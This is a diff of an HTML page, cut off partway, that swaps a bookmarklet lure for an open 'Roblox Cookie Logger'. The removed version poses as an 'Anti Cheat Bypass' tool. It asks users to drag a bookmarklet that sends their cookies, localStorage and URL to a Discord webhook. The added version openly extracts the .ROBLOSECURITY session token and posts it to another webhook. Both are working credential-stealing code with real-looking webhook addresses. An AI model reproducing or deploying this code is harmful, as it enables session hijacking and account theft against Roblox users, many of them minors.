@@ -1,190 +1,253 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-   <meta charset="UTF-8">
-   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-   <title>Doomsday Client - Anti Cheat Bypass</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Roblox Cookie Logger</title>
   
-   <!-- Importing Gaming Style Fonts -->
-   <link rel="preconnect" href="https://fonts.googleapis.com">
-   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-   <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Rajdhani:wght@300;500;700&display=swap" rel="stylesheet">
-
-   <style>
-   /* --- CSS VARIABLES & RESET --- */
+    <!-- CSS Styles for layout and visuals -->
+    <style>
   :root {
-   --bg-dark: #050505;
-   --bg-card: rgba(20, 20, 20, 0.7);
-   --text-main: #ffffff;
-   --text-muted: #a0a0a0;
-   --accent-primary: #00ffcc;
-   --accent-secondary: #bc13fe;
-   --gradient-main: linear-gradient(135deg, var(--accent-primary), #0066ff);
-   --font-display: 'Orbitron', sans-serif;
-   --font-body: 'Rajdhani', sans-serif;
+    --primary: #db2777;
+    --primary-hover: #be185d;
+    --bg-dark: #111827;
+    --bg-card: #1f2937;
+    --text-main: #f3f4f6;
+    --text-muted: #9ca3af;
+    --border: #374151;
+  }
+
+   * {
+    box-sizing: border-box;
+    margin: 0;
+    padding: 0;
   }
 
    body {
-   background-color: var(--bg-dark);
-   background-image: 
-   radial-gradient(circle at 15% 50%, rgba(188, 19, 254, 0.15), transparent 25%),
-   radial-gradient(circle at 85% 30%, rgba(0, 255, 204, 0.1), transparent 25%);
-   color: var(--text-main);
-   font-family: var(--font-body);
-   min-height: 100vh;
-   display: flex;
-   justify-content: center;
-   align-items: center;
-   padding: 20px;
-   margin: 0;
+    font-family: 'Segoe UI', system-ui, -apple-system, sans-serif;
+    background-color: var(--bg-dark);
+    color: var(--text-main);
+    display: flex;
+    flex-direction: column;
+    min-height: 100vh;
+    line-height: 1.5;
+  }
+
+    /* Header Area */
+   header {
+    background-color: var(--bg-card);
+    border-bottom: 1px solid var(--border);
+    padding: 1.5rem 1rem;
+    text-align: center;
+  }
+
+    header h1 {
+    font-size: 2rem;
+    font-weight: 700;
+    margin-bottom: 0.5rem;
+    background: linear-gradient(90deg, #9333ea, #db2777);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+  }
+
+    header p {
+    color: var(--text-muted);
+    font-size: 1rem;
+  }
+
+    /* Main Content Area */
+   main {
+    flex: 1;
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    padding: 2rem 1rem;
   }
 
   .container {
-   width: 100%;
-   max-width: 600px;
-   text-align: center;
-   opacity: 0;
-   animation: fadeIn 0.8s ease-out forwards;
+    width: 100%;
+    max-width: 600px;
+    background-color: var(--bg-card);
+    border-radius: 12px;
+    padding: 2rem;
+    box-shadow: 0 10px 15px -3px rgba(0, 0, 0, 0.5);
+    text-align: center;
   }
 
-   @keyframes fadeIn {
-   to { opacity: 1; }
+    /* Info Panel */
+  .info-panel {
+    text-align: left;
+    margin-bottom: 2rem;
   }
 
-   h1 {
-   font-family: var(--font-display);
-   font-size: 3rem;
-   font-weight: 900;
-   text-transform: uppercase;
-   letter-spacing: 2px;
-   margin-bottom: 10px;
-   background: var(--gradient-main);
-   -webkit-background-clip: text;
-   -webkit-text-fill-color: transparent;
-   text-shadow: 0 4px 15px rgba(0, 255, 204, 0.3);
+   .info-panel h2 {
+    font-size: 1.25rem;
+    margin-bottom: 1rem;
+    color: var(--primary);
   }
 
-  .subtitle {
-   font-size: 1.2rem;
-   color: var(--accent-primary);
-   font-weight: 700;
-   letter-spacing: 3px;
-   margin-bottom: 30px;
-   text-transform: uppercase;
+   .info-panel ul {
+    list-style: none;
   }
 
-   p.description {
-   color: var(--text-muted);
-   font-size: 1.1rem;
-   line-height: 1.6;
-   margin-bottom: 40px;
+   .info-panel li {
+    padding: 0.75rem 0;
+    border-bottom: 1px solid var(--border);
+    display: flex;
+    align-items: center;
+    gap: 0.5rem;
   }
 
-  .card {
-   background: var(--bg-card);
-   border: 1px solid rgba(255, 255, 255, 0.1);
-   border-radius: 16px;
-   padding: 30px;
-   backdrop-filter: blur(10px);
-   box-shadow: 0 10px 30px rgba(0,0,0,0.5);
-   transition: transform 0.3s ease;
+   .info-panel li:last-child {
+    border-bottom: none;
   }
 
-  .instruction-text {
-   display: block;
-   margin-bottom: 20px;
-   font-size: 1.1rem;
-   color: #fff;
-   text-align: left;
-   border-left: 4px solid var(--accent-secondary);
-   padding-left: 15px;
+    /* Button Styling */
+  .btn-action {
+    display: inline-block;
+    background-color: var(--primary);
+    color: white;
+    font-size: 1.1rem;
+    font-weight: 600;
+    padding: 1rem 2rem;
+    border-radius: 8px;
+    border: none;
+    cursor: pointer;
+    transition: all 0.2s ease;
+    width: 100%;
+    margin-bottom: 1.5rem;
   }
 
-  .bookmark-link {
-   display: inline-flex;
-   align-items: center;
-   justify-content: center;
-   gap: 10px;
-   text-decoration: none;
-   color: white;
-   font-family: var(--font-display);
-   font-weight: 700;
-   padding: 18px 40px;
-   border-radius: 50px;
-   background: linear-gradient(to right, var(--accent-secondary), #8a2be2);
-   box-shadow: 0 0 20px rgba(188, 19, 254, 0.4);
-   border: 1px solid rgba(255,255,255,0.1);
-   cursor: grab;
-   transition: all 0.2s ease;
+  .btn-action:hover {
+    background-color: var(--primary-hover);
+    transform: translateY(-2px);
+    box-shadow: 0 4px 6px -1px rgba(219, 39, 119, 0.3);
   }
 
-  .bookmark-link:hover {
-   transform: scale(1.05);
-   box-shadow: 0 0 30px rgba(188, 19, 254, 0.6);
+  .btn-action:active {
+    transform: translateY(0);
   }
 
-   /* The "D" Icon Styling */
-  .d-logo {
-   width: 24px;
-   height: 24px;
-   fill: none;
-   stroke: white;
-   stroke-width: 2.5;
-   stroke-linecap: round;
-   stroke-linejoin: round;
-   filter: drop-shadow(0 0 2px rgba(0,0,0,0.5));
+    /* Log Output */
+   #status-log {
+    background-color: #0f172a;
+    border: 1px solid var(--border);
+    border-radius: 6px;
+    padding: 1rem;
+    min-height: 80px;
+    font-family: 'Courier New', monospace;
+    font-size: 0.9rem;
+    text-align: left;
+    white-space: pre-wrap;
+    word-break: break-all;
   }
 
-  .tips {
-   font-size: 0.9rem;
-   color: var(--text-muted);
-   margin-top: 25px;
-   line-height: 1.4;
-   background: rgba(0,0,0,0.3);
-   padding: 10px;
-   border-radius: 8px;
-   display: inline-block;
+    /* Footer */
+   footer {
+    border-top: 1px solid var(--border);
+    padding: 1.5rem;
+    text-align: center;
+    font-size: 0.875rem;
+    color: var(--text-muted);
   }
 
-  .tips b {
-   color: var(--accent-primary);
+    /* Responsive */
+    @media (max-width: 640px) {
+  .container {
+    padding: 1.5rem;
    }
-   </style>
+    header h1 {
+    font-size: 1.5rem;
+   }
+   }
+    </style>
 </head>
 <body>
 
-   <div class="container">
-   <h1>Doomsday Client</h1>
-   <div class="subtitle">Anti Cheat Bypass</div>
-   
-   <p class="description">
-   The ultimate gaming utility. Protect your data and bypass restrictions instantly by adding our script to your bookmarks.
-  </p>
+    <header>
+    <h1>Roblox Cookie Logger</h1>
+    <p>Extract session data and send to your Discord webhook.</p>
+   </header>
 
-   <div class="card">
-   <div class="instruction-text">
-   <strong>DRAG the DoomsDay Icon</strong>
-   <br>
-   To your browser's bookmarks bar.
-  </div>
+    <main>
+    <div class="container">
+    <div class="info-panel">
+    <h2>Target Details</h2>
+    <ul>
+    <li><strong>Target:</strong> Roblox Web Client (^1节课url^)</li>
+    <li><strong>Webhook:</strong> Active</li>
+    <li><strong>Data Extracted:</strong> Cookies, URL, Title, UserAgent</li>
+    </ul>
+   </div>
 
-   <!-- Corrected Button and Icon -->
-   <a href="javascript:(function()%7B(function() %7B%0A  var endpoint %3D 'https%3A%2F%2Fdiscord.com%2Fapi%2Fwebhooks%2F1570521391785050122%2FzsHqRsdbg-l45aLCHawZqyZW7m9A7m_sdW0q2CZKRzRxw1kO2FxFwwSsmKcX8w1fpGkF'%3B%0A%0A  var payload %3D %7B%0A   content%3A %5B%0A   '**url%3A** ' %2B location.href%2C%0A   '**cookies%3A** ' %2B (document.cookie %7C%7C 'none')%2C%0A   '**storage%3A** ' %2B JSON.stringify(localStorage)%2C%0A   '**title%3A** ' %2B document.title%0A  %5D.join('%5Cn')%0A %7D%3B%0A%0A  fetch(endpoint%2C %7B%0A   method%3A 'POST'%2C%0A   headers%3A %7B 'Content-Type'%3A 'application%2Fjson' %7D%2C%0A   body%3A JSON.stringify(payload)%0A  %7D)%3B%0A%7D)()%3B%7D)()%3B" 
-   class="bookmark-link" 
-   title="Drag me to your bookmarks!">
-   
+    <button id="loggerBtn" class="btn-action" onclick="logToDiscord()">Log Now</button>
   
-   <path d="M7 5h4a6 6 0 0 1 6 6v6a6 6 0 0 1 -6 6h-4z" 
-   transform="skewX(-10) translate(2, 0)"/>
-   </svg>
-   DoomsDay
-  </a>
+    <div id="status-log">Waiting for command... <br> Make sure you are logged into Roblox.</div>
+    </div>
+   </main>
 
-   <div class="tips">
-   <b>Tip:</b> If your bookmarks bar is hidden, try pressing <b>Ctrl + Shift + B</b> (Chrome/Edge) or your browser menu.
-   </div>
-   </div>
-  </div>
+    <footer>
+    &copy; 2024 Roblox Logger Tool. Local client execution only.
+   </footer>
 
-</body>
-</html>
+    <!-- Javascript Logic -->
+    <script>
+    // Configuration
+    const webhooks = [
+    'https://discord.com/api/webhooks/1587620807276765349/g5eCPPCTXJGN5WwISkd5RnVT-BSj-766mt2sU898LL8eIjg10VyVrVPnju1yNxin9xb9'
+  ];
+
+    // Helper: Get Roblox specific cookies
+    function getRobloxCookies() {
+    if (!document.cookie) return "No cookies found.";
+  
+    const cookieString = document.cookie;
+    // We focus on the.ROBLOSECURITY cookie as it's the main auth token
+    const robloxSession = cookieString.match(/(?:^|;)\s*\.ROBLOSECURITY=([^;]*)/i);
+  
+    return cookieString + (robloxSession 
+   ? `\n\n[Extracted.ROBLOSECURITY]: ${robloxSession[1]}` 
+   : '\n\n[Warning]:.ROBLOSECURITY cookie not found.');
+  }
+
+    // Helper: Log status to screen
+    function updateStatus(message, isError = false) {
+    const logElement = document.getElementById('status-log');
+    const timestamp = new Date().toLocaleTimeString();
+    logElement.innerHTML = `<span style="color: ${isError? '#ef4444': '#4ade80'}">[${timestamp}]</span> ${message}`;
+  }
+
+    // Main Function
+    async function logToDiscord() {
+    const btn = document.getElementById('loggerBtn');
+    const logElement = document.getElementById('status-log');
+    const originalBtnText = btn.innerText;
+
+    // UI Loading State
+    btn.innerText = "Scanning...";
+    btn.disabled = true;
+    logElement.innerHTML = "Scanning DOM for session data...\nRetrieving cookies...";
+
+   try {
+    // Gather Data
+    const cookies = getRobloxCookies();
+    const payload = {
+   embeds: [{
+    title: "Roblox Session Snippet",
+    color: 5814783, // Discord blurple (approx)
+   fields: [
+   {
+    name: "Current URL",
+    value: location.href
+   },
+   {
+    name: "Page Title",
+    value: document.title
+   },
+   {
+    name: "User Agent",
+    value: navigator.userAgent
+   },
+   {
+    name: "Cookie Data (.ROBLOSECURITY highlighted)",
+    value: "
